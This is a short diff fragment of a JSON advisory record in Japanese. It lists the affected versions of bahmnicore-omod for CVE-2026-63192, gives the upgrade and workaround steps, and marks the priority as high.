+        "affected_ja": "bahmnicore-omod 0.93.1 未満、および 1.0.0 以上 2.0.1 未満",
+        "action_ja": "bahmnicore-omod 0.93.1 または 2.0.1 以降へ更新してください。この検索を使わない場合は、グローバルプロパティ emrapi.sqlSearch.highRiskPatients を削除すると回避できます。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-63192"
+    }
+  ],
+  "overflow_items": []
+}
